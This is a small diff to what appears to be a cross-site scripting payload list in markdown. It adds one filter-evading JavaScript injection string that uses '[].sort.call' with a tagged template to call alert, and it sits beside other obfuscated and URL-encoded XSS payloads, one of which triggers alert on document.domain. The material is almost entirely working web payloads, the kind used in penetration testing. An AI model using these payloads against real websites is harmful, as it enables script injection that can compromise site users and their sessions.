@@ -260,6 +260,9 @@ var%20xhacked%3D%28function%28%29%7B%5Cu%7B000000000061%7D%5Cu%7B00000000006c%7D
 ```
 %27;Function`xss${%27alert\x28document.domain\x29%27}xss```;//
 ```
+```
+%27;[].sort.call`${alert}xss`;//
+```
 
 ## Override the getter for User Agent is pulled from browser vs header
 ```javascript
